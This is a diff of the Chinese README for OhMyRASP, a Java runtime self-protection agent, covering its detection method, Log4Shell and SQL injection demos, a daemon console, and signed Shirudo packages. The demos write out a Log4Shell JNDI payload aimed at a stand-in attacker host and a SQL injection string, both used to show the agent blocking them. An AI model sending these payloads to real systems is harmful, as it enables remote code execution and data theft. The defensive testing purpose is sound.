@@ -1,6 +1,21 @@
 # OhMyRASP
 
-基于字节码插桩、调用栈分析与请求上下文关联的自托管 Java RASP。覆盖 JDK 8 至 25 各 LTS 版本（JDK 11 以上的中间版本默认兼容），既可以配合 Rust Host Daemon 与 Go/React 控制平面集中管控，也可以作为签名 [shirudo](https://github.com/shirudo-dev/shirudo) Java upatch 在目标机上无守护进程独立运行。
+OhMyRASP 是一个 Java agent。它在利用必须调用的那个方法上拦住利用，这个方法叫 sink。`ProcessBuilder.start`、`InitialContext.lookup`、`Statement.execute` 和 `ObjectInputStream.resolveClass` 都是 sink。
+
+放在应用前面的过滤器只能看到请求的字节，看不到应用拿这些字节做了什么。agent 运行在 JVM 内部，读到的是应用传给 sink 的参数。它根据下面几类证据判断这次调用。
+
+- **Taint inference，即污点推断。** 参数里出现了请求输入，agent 由此推断攻击者控制了参数的一部分。`id`、`or` 这样的短输入只在作为完整单词出现时才算匹配，所以不会匹配到 `grid` 或 `order` 里面。URL 解码、Unicode 反转义、HTML 实体解码和 Base64 解码之后的输入也参与匹配。除了 MyBatis mapper 的 SQL，agent 不在应用内部跟踪数据。
+- **Syntactic confinement，即语法约束。** 应用把输入拼进 SQL 文本时，输入只有落在一个字面量之内才安全。请求输入在引号之外贡献了 SQL 结构时，agent 标记这条语句。
+- **调用栈。** sink 之上的栈帧说明这次调用是怎么来的。进程启动发生在 OGNL 或 SpEL 表达式引擎的栈帧之下时，agent 把它当作利用。Java 8、11、17 的构建对反序列化器的栈帧也这样处理。
+- **参数本身。** 有些参数不需要请求也是利用。例如 agent 反序列化名单上的类、`ldap://host/name` 这样的远程 JNDI 名称、反弹 shell 命令。`block` 模式下，这类调用不在 HTTP 请求里也会被拦下。
+
+agent 运行在 `block` 模式时，会拦下阻断规则命中的调用。只记录的规则记下检测结果，调用照常执行。`monitor` 模式对所有规则都这样处理。
+
+仓库用真实利用来测试规则。[`java-agent/acceptance/vulhub/`](java-agent/acceptance/vulhub/) 下的每个脚本对两个 [Vulhub](https://github.com/vulhub/vulhub) 容器跑同一个利用。一个容器不挂 agent，利用必须在那里成功。在另一个容器里，agent 必须拦下利用。Confluence 和 Jira 的 setup-boundary 脚本是例外。[`docs/development/vulhub-coverage.md`](docs/development/vulhub-coverage.md) 列出已审计的 Vulhub 快照里的每个 Java 目标及其证据。误报方面，[`java-agent/scripts/FpReport.java`](java-agent/scripts/FpReport.java) 把正常输入交给检测器。`benign-app-replay` 探针让普通流量经过一个挂着 agent 的 servlet 应用，agent 处于 `block` 模式。
+
+`ohmyrasp-agent-all.jar` 这一个文件里有分别对应 JDK 8、JDK 11、JDK 17，以及 JDK 21 及更高版本的 agent 构建。JAR 启动与 JVM 匹配的那个构建。agent 里没有脚本引擎。它不连接其他主机。默认情况下它把事件追加到 `/tmp/ohmyrasp-events.jsonl`。`ohmyrasp-daemon` 是同一台主机上的 Rust 进程，它读取这个文件。daemon 可以在不重启 JVM 的情况下把模式设为 `off`、`monitor` 或 `block`。控制平面是一个 Go API 加一个 Web 控制台，由你自己部署。把 daemon 接到控制平面之后，daemon 上报检测结果并拉取策略。用控制平面下发策略。Web 控制台显示每个已接入 JVM 的检测结果。
+
+部署 agent 之前，先读[边界与取舍](#适合你吗与边界取舍)。
 
 [![CI](https://github.com/xuing/oh-my-rasp/actions/workflows/control.yml/badge.svg)](https://github.com/xuing/oh-my-rasp/actions/workflows/control.yml)
 [![Release](https://img.shields.io/github/v/release/xuing/oh-my-rasp?include_prereleases)](https://github.com/xuing/oh-my-rasp/releases)
@@ -10,9 +25,79 @@
 
 **语言：** [English](README.md) | 简体中文
 
-## 本地体验一次拦截
+![OhMyRASP Web 控制台的“威胁”页](docs/images/console-threats.zh-CN.png)
 
-只需要 Docker，启动挂载 `block` 模式 agent 的 Tomcat 11 与 daemon 本地控制台（首次从源码构建通常需要 1–2 分钟，视网络与 CPU 而定）：
+Web 控制台列出 agent 在演示应用中检测到的攻击。
+
+## 看 agent 拦下一次攻击
+
+### 不构建，拦截一次 Log4Shell
+
+这一节把已发布的 agent JAR 挂到一个 Solr 容器上，容器里的 Log4j 有漏洞。这个漏洞是 Log4Shell，编号 CVE-2021-44228。你发送一个 Log4Shell 请求，然后在容器日志里读到拦截事件。你需要 Docker、`curl` 和一个 POSIX shell。
+
+1. 从最新 Release 下载 agent JAR。
+
+```bash
+curl -fsSLO https://github.com/xuing/oh-my-rasp/releases/latest/download/ohmyrasp-agent-all.jar
+```
+
+当前目录下出现 `ohmyrasp-agent-all.jar`。
+
+2. 用 [Vulhub](https://github.com/vulhub/vulhub) 镜像启动 Solr，并挂上 agent。
+
+```bash
+docker run -d --name ohmyrasp-solr -p 8983:8983 \
+	-v "$PWD/ohmyrasp-agent-all.jar:/opt/ohmyrasp/ohmyrasp-agent-all.jar:ro" \
+	-e SOLR_OPTS="-javaagent:/opt/ohmyrasp/ohmyrasp-agent-all.jar -Dohmyrasp.standalone=true" \
+	vulhub/solr:8.11.0
+```
+
+Docker 打印容器 ID。`-Dohmyrasp.standalone=true` 选择[独立模式](docs/agent.md#operating-modes)，这个模式会拦截，并把事件写到 `stderr`。
+
+3. 等 Solr 就绪。
+
+```bash
+until curl -sf -o /dev/null "http://localhost:8983/solr/admin/info/system"; do sleep 2; done
+```
+
+命令不打印任何内容。Solr 就绪后它返回，大约需要半分钟。
+
+4. 发送 Log4Shell 请求。这个请求让 Log4j 去攻击者指定的 LDAP 服务器上查找一个名称。
+
+```bash
+curl -s -o /dev/null -w '%{http_code}\n' -G "http://localhost:8983/solr/admin/cores" \
+	--data-urlencode 'action=${jndi:ldap://attacker.example:1389/Exploit}'
+```
+
+`curl` 打印 `400`。挂不挂 agent，Solr 都会拒绝这个未知的 action，所以状态码看不出拦截。
+
+5. 在容器日志里读拦截事件。
+
+```bash
+docker logs ohmyrasp-solr 2>&1 | grep ohmyrasp-detection
+```
+
+你会看到不止一行，每行都和下面这行类似，因为 Log4j 处理一个请求时会多次解析这个名称。
+
+```json
+{"event":"ohmyrasp-detection","timestamp":1796465024417,"hook":"InitialContext.lookup","algorithm":"java8_jndi_remote_lookup","action":"block","confidence":92,"message":"Remote JNDI lookup reached a Java 8 naming sink","details":{"lookup":"ldap://attacker.example:1389/Exploit","decision_basis":"url_scheme_selection"}}
+```
+
+6. 删除容器。
+
+```bash
+docker rm -f ohmyrasp-solr
+```
+
+Docker 打印 `ohmyrasp-solr`。
+
+想看 Log4j 从不挂 agent 的容器里向外连接，运行 [`java-agent/acceptance/vulhub/log4j/solr-java8.sh`](java-agent/acceptance/vulhub/log4j/solr-java8.sh)。脚本把请求发给那个容器，并用一个监听端口记录这次连接。
+
+### 运行带 daemon 控制台的演示
+
+你启动两个容器。一个容器运行故意留有漏洞的 Tomcat 11 应用。演示把 agent 挂到这个应用上，卷是新建的时，agent 以 `block` 模式启动。另一个容器运行 `ohmyrasp-daemon`。你攻击这个应用，然后打开 daemon 控制台。Docker 从源码构建 agent、应用和 daemon。首次构建需要几分钟。
+
+在本仓库的克隆目录里运行下面的命令。
 
 ```bash
 cd java-agent
@@ -26,7 +111,9 @@ curl -i -G --data-urlencode "value=' OR '1'='1" "http://localhost:18090/rasp/sql
 curl -s "http://localhost:7070/api/events?limit=5"
 ```
 
-在浏览器中打开 `http://localhost:7070` 可查看 daemon 实时攻击事件、hook 耗时及在线切换运行模式（`off` / `monitor` / `block`）。
+在浏览器中打开 `http://localhost:7070`。daemon 控制台显示攻击日志、运行模式的开关，以及触发次数最多的那些检测算法的开关。**Business latency impact** 面板显示单次 hook 调用耗时的分位数。样本来自实时流量，其中包括演示自带的健康检查。
+
+![一轮攻击和正常请求之后的 daemon 控制台](docs/images/daemon-console.png)
 
 > 演示应用默认占用 `18090` 端口（与控制平面 API 端口相同），同时运行两者时可通过 `OHMYRASP_DEMO_PORT` 改绑端口。
 
@@ -40,7 +127,7 @@ OhMyRASP 适合运行在 JDK 8 至 25 各 LTS 版本（以及 JDK 11 以上的�
 
 **边界与取舍：**
 
-- **基于特征与子串关联，而非字节码数据流污点追踪：** 检测器在 sink 处通过 `ThreadLocal<RequestContext>` 进行请求参数子串匹配并分析实时调用栈；跨多层字符串变换或脱离 HTTP 上下文的异步执行链不会做字节码级数据流传播，除非命中调用栈或 sink 特征规则。
+- **污点推断（taint inference），而非污点追踪：** 检测器在 sink 处通过 `ThreadLocal<RequestContext>` 进行请求参数子串匹配并分析实时调用栈；跨多层字符串变换或脱离 HTTP 上下文的异步执行链不会做字节码级数据流传播，除非命中调用栈或 sink 特征规则。
 - **JVM 进程内信任边界：** `-javaagent` 运行在被保护 JVM 内部。`root` 或启动 JVM 的用户可以直接去掉 `-javaagent` 或覆盖未锁定环境变量；如需抗 `root` 篡改边界，需将签名 shirudo JAR（`lock_config=true`）与内核级强制策略（例如 shirudo BPF upatch）组合部署。
 - **预发布阶段：** OhMyRASP 目前为实验性预发布软件，API、策略 schema 与打包格式在 `1.0` 前仍可能调整。
 
@@ -79,43 +166,6 @@ OhMyRASP 不在网络边界对 HTTP 报文做正则猜谜，而是直接把检�
 - **热路径非阻塞写盘：** 告警异步进入本地 NDJSON spool（shirudo 独立模式下直接写 `stderr`），运行模式（`off` / `monitor` / `block`）可热切换而无需重启 JVM。
 
 完整技术细节见 [docs/detection.md](docs/detection.md)。
-
-## Shirudo Java Upatch 独立包
-
-对于使用 **[shirudo](https://github.com/shirudo-dev/shirudo)** 拉取式、ML-DSA-87 签名、TPM2 度量体系的 Linux 目标机，OhMyRASP 在 [`deploy/shirudo/`](deploy/shirudo/README.md) 提供了开箱可签的 **Shirudo Java Upatch 打包方案**：
-
-只需安装一个包：**`ohmyrasp`**。它包含全部 Agent 线路，主机上每个 JVM（Java 8 到 Java 25）都会启动与自身 Java 版本匹配的那一条。没有匹配线路的 JVM 只会向 `stderr` 写一行 JSON 并在无保护下启动，启动器从不中止 JVM。同一台主机上再装其他 OhMyRASP 包也无妨：每个 JVM 只会启动一条线路。
-
-| 包名 | 启动于 | Upatch / JAR 文件名 | Gradle 模块 |
-|---|---|---|---|
-| **`ohmyrasp`**（默认） | Java 8 到 25，按版本选线路 | `ohmyrasp.jar` | `:agents:all` |
-| `ohmyrasp-java8` | 仅 Java 8 | `ohmyrasp-java8.jar` | `:agents:java8` |
-| `ohmyrasp-java11` | Java 11 及更高 | `ohmyrasp-java11.jar` | `:agents:java11` |
-| `ohmyrasp-java17` | Java 17 及更高 | `ohmyrasp-java17.jar` | `:agents:java17` |
-| `ohmyrasp-java21` | Java 21 及更高（含 Java 25） | `ohmyrasp-java21.jar` | `:agents:java21` |
-
-按 Java 版本拆分的包适用于只运行单一 Java 版本的主机。通用包还在其 Beefile 的 `fixes` 字段中列出了 Agent 已能阻断其测试过的利用路径的漏洞公告（由 shirudo 后端读取），清单见 [deploy/shirudo/ohmyrasp/README.md](deploy/shirudo/ohmyrasp/README.md)。
-
-该系列包内置 `META-INF/ohmyrasp-shirudo.properties`（`standalone=true`、`lock_config=true`、`mode=block`、`control=none`、`log=stderr`、`latency_sample=0`）：
-
-- **零后台线程**：不启动控制文件轮询线程与本地写盘线程。
-- **防配置降级**：`lock_config=true` 只从已签名 JAR 内部加载，目标机上的 `/tmp/ohmyrasp-control.json` 或 `OHMYRASP_MODE=off` 等环境变量均无法关闭阻断。
-- **请求之外同样阻断**：HTTP 请求之外的检测结果与请求内一样被阻断，云厂商自身的凭证客户端读取实例元数据和主线少数按请求定义的规则除外（[请求之外](docs/detection.md#outside-an-http-request)）。通用包 `ohmyrasp.jar` 还会烘焙 `outside_request`（默认 `block`，构建时加 `--outside-request log` 则为 `log`）。
-- **零落盘噪声**：结构化 JSON 检测事件直接输出到 JVM `stderr`，不在 `/tmp` 生成 `ohmyrasp-events.jsonl`，也不打印 `hook_latency` 采样。
-
-你可以从 [GitHub Releases](https://github.com/xuing/oh-my-rasp/releases) 直接下载预构建的 `ohmyrasp-shirudo-upatches-<version>.tar.gz`，或在本地构建并运行实机容器冒烟测试：
-
-```sh
-# 使用 Operator 的 ML-DSA-87 私钥构建并签名全部 .bee 包
-./deploy/shirudo/build-all.sh "<version>" --keys-dir "<keys>"
-
-# 或仅构建 JAR 并运行 Beefile 校验与 Temurin 8/11/17/21/25 容器冒烟测试
-./deploy/shirudo/build-all.sh --jar-only
-./deploy/shirudo/verify-shirudo-upatch.sh
-./deploy/shirudo/smoke-test.sh
-```
-
-`shirudo bpm install`、Java 8 `JAVA_TOOL_OPTIONS` 1024 字节限制、容器挂载方式及安全边界详见 [deploy/shirudo/README.md](deploy/shirudo/README.md)。
 
 ## 快速开始
 
@@ -171,7 +221,7 @@ docker compose --env-file .env -f docker-compose.yml up -d --build
 | Grafana / Prometheus / Alertmanager | `:13000` / `:19090` / `:19093` |
 | ClickHouse HTTP | `http://<host>:18123` |
 
-使用 `admin@ohmyrasp.local` 与 `OHMYRASP_BOOTSTRAP_ADMIN_PASSWORD` 登录控制台创建应用获取 `app_id`、`app_secret` 与 `environment_id`，然后启动[宿主机守护进程](daemon/README.md)并挂载 Agent 到目标 JVM（双方默认使用 `/tmp/ohmyrasp-events.jsonl` 与 `/tmp/ohmyrasp-control.json`）：
+使用 `admin@ohmyrasp.local` 与 `OHMYRASP_BOOTSTRAP_ADMIN_PASSWORD` 登录控制台创建应用并为它创建环境，获取 `app_id`、`app_secret` 与 `environment_id`，然后启动[宿主机守护进程](daemon/README.md)并挂载 Agent 到目标 JVM（双方默认使用 `/tmp/ohmyrasp-events.jsonl` 与 `/tmp/ohmyrasp-control.json`）：
 
 ```bash
 # 1. 启动宿主机守护进程（负责注册、策略同步、离线缓存与事件上报）
@@ -188,36 +238,17 @@ java -javaagent:/opt/ohmyrasp/ohmyrasp-agent-all.jar \
 
 完整操作见 [docs/getting-started.md](docs/getting-started.md)。
 
-### 可选语义决策模型检测（例如 Jev）
+### 可选的语义决策模型
 
-每个适合语义探测的检测入口（`command`、`deserialization`、`expression`、`fileupload`、`jndi`、`readfile`、`request`、`sql`、`ssrf`、`writefile`、`xxe`）均提供可选、**默认关闭**的语义决策模型检测算法（`*_semantic_decision`）；纯二进制边界检查（如 `base64`）不纳入语义探测。默认关闭时仅做一次 volatile 布尔判断，零内存分配、零网络开销。
+语义决策模型是一个可选的检测器，默认关闭。打开之后，agent 可以把一个案例发给外部模型服务，并按返回的结论处理。案例有两种。一种是内置规则没有命中的输入，另一种是内置规则已经命中的结果。默认情况下，只有本地预筛认为可疑的未命中输入才会被发送。请求由 `ohmyrasp-daemon` 发出，所以 JVM 不连接模型服务，也不持有模型服务的 API 密钥。检测器关闭时，它在每个 sink 上的开销是一次 volatile 字段读取。[docs/decision-model.md](docs/decision-model.md) 说明检测器如何工作、如何配置，文档为英文。
 
-为了将外网访问、TLS、上游模型协议兼容与 API 密钥彻底隔离在业务 JVM 之外，由 **Rust 宿主机守护进程**统一代理语义决策：
+## Shirudo Java Upatch 独立包
 
-- 守护进程负责对接上游模型服务（默认支持 TypeSafe AI Jev System One `https://api.typesafe.ai/v1/systemone`，同时支持 OpenAI Decisions API `openai_decisions` `https://api.openai.com/v1/decisions` 与 `gpt-6-luna`、`generic_http` 与 `openai_compatible`），将 `OHMYRASP_DECISION_MODEL_API_KEY` 严格保存在宿主机守护进程本地（绝不存于云端策略、不写入 `control.json`、也不会在更换提供商或目标源时转发），显式分离本地基线与云端叠加所有权，禁用上游 HTTP 重定向，对云端下发的上游地址强制校验公网 `https://` 与 DNS 解析结果，在发起上游请求前再次强制校验 URI 白名单/排除列表，限制最大并发评估数，并提供共享 TTL 缓存、熔断器与 Prometheus 指标。
-- 本地代理地址（`unix_socket` 与/或回环 `endpoint`）以及每次启动轮换的 32 字节本地认证令牌仅写入严格限权的 `decision-broker.json` 引导文件（`0600`/`0640`，绝不写入 `control.json` 或 `control.json.bak`）；`control.json` 仅保留非涉密策略。Unix Domain Socket 监听端还会通过内核 `SO_PEERCRED` 校验本地对端身份。
-- Java Agent（主线及旧版回溯线路统一）禁用态在调用 `currentRequest()`、触碰 `ThreadLocal` 或 Servlet 接口前仅做一次 volatile 布尔判断；启用时对控制/引导文件及其祖先目录执行无符号链接属主与权限校验（遇到不可信 `control.json` 整份拒绝并保留上次可信状态，守护进程重启后自动热重载轮换后的 `decision-broker.json`），并通过非阻塞 `SocketChannel`（彻底绕过 JVM HTTP/SOCKS 代理与 DNS、全程受 `timeout_ms` 单调截止时间约束）先完成双向认证握手（`POST /api/decision/challenge` -> `POST /api/decision/evaluate` 或 `POST /api/decision/observe`，一次性防重放 + 单次交换密钥的 `hmac-ctr-v2` 加密认证）后再发送脱敏、遵循正文隔离边界且有长度上限的运行时上下文。
-- 在活跃 HTTP Servlet 分发期间，Agent 会按需在当前请求帧上挂载有界结构化前置合规 Sink 活动面包屑环形缓冲区（`request_chain`，请求退出自动清理、嵌套转发/包含严格隔离）与单请求跨 Sink 预算门控（保留同请求先前语义阻断指纹供重试强制生效，并在 `fail_mode=closed` 预算耗尽时显式 fail-closed），使多阶段攻击链（如 `fileupload -> readfile -> command`）能够保留前置上下文且不被高频重复读取放大调用。对于不可阻断的检测点（如 `monitor` 模式、策略配置为仅 `log` 的规则或仅记录作用域），Agent 自动路由至非阻塞 `POST /api/decision/observe`（校验回显 `observation_id` 后确认 `202 Accepted`，覆盖准备与握手全链路的本地接纳上限 `<= 150ms`，不在 JVM 内新增后台线程），将外网模型延迟移出业务线程，由守护进程在有界内存工作池中以独立并发配额（确保同步阻断始终保留配额且观测异常不触发同步熔断）异步评分并将命中结果（`action="log"`）写入持久化 WAL Outbox。
-- 触发条件受入口白名单（`enabled_hooks`，为空时禁用全部入口）、可选 URI 白名单/排除列表、本地快速可疑预筛（默认 `require_suspicious=true`）以及 `trigger_mode`（`suspicious_miss`、`adjudicate_findings` 或 `both`）共同门控。
-- 校准概率门控默认为 **`block_threshold = 0.85`**（拦截模式下 `p >= 0.85` 阻断请求）与 **`log_threshold = 0.50`**（`0.50 <= p < 0.85` 记录附带 `decision_probability` 的告警日志，低于 `0.50` 静默放行），默认 `timeout_ms = 1500`、`fail_mode = open`（可切换为 `closed`）。
+[shirudo](https://github.com/shirudo-dev/shirudo) 是基于 eBPF 的安全平台，采用拉取式、带签名的部署模型。Java upatch 是带签名的 shirudo 包，里面有一个 JAR。JVM 把这个 JAR 当作 Java agent 加载。OhMyRASP 在 [`deploy/shirudo/`](deploy/shirudo/README.md) 提供 Java upatch 包。
 
-| 配置方式 | 配置说明 |
-|---|---|
-| Web 控制台 | **保护配置 -> 语义决策模型**（按应用/环境保存 `protection.decision_model`，支持一键重置恢复继承或宿主机默认配置；云端地址仅允许不含凭据/查询参数/片段的公网 `https://`，上游 API 密钥由各宿主机守护进程本地保管） |
-| 宿主机守护进程环境变量 / TOML / CLI | `OHMYRASP_DECISION_MODEL_ENABLED=true`、`OHMYRASP_DECISION_MODEL_PROVIDER=jev`（或 `openai_decisions`、`generic_http`、`openai_compatible`）、`OHMYRASP_DECISION_MODEL_API_KEY=<key>`、`OHMYRASP_DECISION_MODEL_MODEL=jev-latest`（或 `gpt-6-luna`）、`OHMYRASP_DECISION_MODEL_UNIX_SOCKET=/run/ohmyrasp/decision-broker.sock`、`OHMYRASP_DECISION_MODEL_BOOTSTRAP_PATH=/run/ohmyrasp/decision-broker.json`、`OHMYRASP_DECISION_MODEL_BLOCK_THRESHOLD=0.85`、`OHMYRASP_DECISION_MODEL_LOG_THRESHOLD=0.50`、`OHMYRASP_DECISION_MODEL_HOOKS=sql,command,request`、`OHMYRASP_DECISION_MODEL_URI_ALLOWLIST=/api/*`、`OHMYRASP_DECISION_MODEL_URI_EXCLUDELIST=/healthz`（也可在 `ohmyrasp-daemon.toml` 的 `[decision_model]` 段落或守护进程控制台 `POST /api/decision/config` 配置） |
-| 独立 Java Agent（自定义本地代理 / 固定引导文件） | `OHMYRASP_DECISION_MODEL_ENABLED=true`、`OHMYRASP_DECISION_BROKER_BOOTSTRAP=/run/ohmyrasp/decision-broker.json`（或 `OHMYRASP_DECISION_BROKER_UNIX_SOCKET` / `OHMYRASP_DECISION_BROKER_ENDPOINT=http://127.0.0.1:19801/api/decision/evaluate` + `OHMYRASP_DECISION_BROKER_TOKEN=<token>`，可选 `OHMYRASP_DECISION_BROKER_UID=<uid>`；及对应 `-Dohmyrasp.decision_broker.*` / `-Dohmyrasp.decision_model.*` JVM 参数；锁定配置的 Shirudo JAR 会忽略外部覆盖） |
+安装 `ohmyrasp` 这个包。运行在 Java 8，或者 Java 11 及更高版本上的 JVM 加载包内 JAR 之后，会启动与自身 Java 版本匹配的 agent 构建。其他 Java 版本上的 JVM 在无保护下启动，并向 `stderr` 写一行 JSON 说明原因。包内的 JAR 不需要 `ohmyrasp-daemon`。运行模式写在已签名的 JAR 里，默认是 `block`。`OHMYRASP_MODE` 和控制文件都改不了运行模式。默认情况下，JAR 不启动控制文件轮询线程，也不启动日志写盘线程。检测事件以 JSON 行输出到 JVM 的 `stderr`，除非启动时用日志覆盖项指定了文件。
 
-```bash
-# 在宿主机守护进程启用 TypeSafe AI Jev（Java Agent 通过 control.json 自动生效）
-OHMYRASP_DECISION_MODEL_ENABLED=true \
-OHMYRASP_DECISION_MODEL_PROVIDER=jev \
-OHMYRASP_DECISION_MODEL_MODEL=jev-latest \
-OHMYRASP_DECISION_MODEL_API_KEY=<typesafe-api-key> \
-OHMYRASP_DECISION_MODEL_BLOCK_THRESHOLD=0.85 \
-OHMYRASP_DECISION_MODEL_LOG_THRESHOLD=0.50 \
-OHMYRASP_DECISION_MODEL_HOOKS=sql,command,expression,jndi,ssrf \
-ohmyrasp-daemon --default-mode block
-```
+预构建的 JAR 和打包制品在 [GitHub Releases](https://github.com/xuing/oh-my-rasp/releases) 下载。[deploy/shirudo/README.md](deploy/shirudo/README.md) 说明哪些 JVM 会加载这个包。它还说明按 Java 版本拆分的包、签名、校验、`ohmyrasp` 包列出的漏洞公告，以及使用限制。
 
 ## 架构
 
